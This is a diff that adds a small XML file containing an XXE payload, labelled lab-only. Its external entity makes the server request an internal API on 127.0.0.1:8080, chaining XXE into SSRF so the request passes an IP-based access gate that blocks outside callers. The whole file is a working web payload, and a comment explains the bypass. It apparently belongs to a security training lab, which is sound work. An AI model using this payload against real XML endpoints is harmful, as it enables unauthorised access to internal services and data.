@@ -1,0 +1,17 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!--
+  LAB-ONLY in-band XXE -> SSRF -> A01 payload for the isolated lab.
+  The SYSTEM entity targets the vulnerable internal API over the loopback interface,
+  so the WAS itself (remoteAddr 127.0.0.1) passes the internal IP gate while an
+  external caller is blocked (403). The real deployment is a single Tomcat on 8080
+  with the vulnerable app at the /a01-vuln context, so the URL is 8080 + /a01-vuln
+  (not a dedicated 8081 port). file:// is intentionally not used: the lab parser
+  allows only the http protocol (ACCESS_EXTERNAL_DTD="http").
+-->
+<!DOCTYPE report [
+  <!ENTITY xxe SYSTEM "http://127.0.0.1:8080/a01-vuln/internal/project?project_id=1">
+]>
+<report>
+  <title>Security Audit Report</title>
+  <content>&xxe;</content>
+</report>
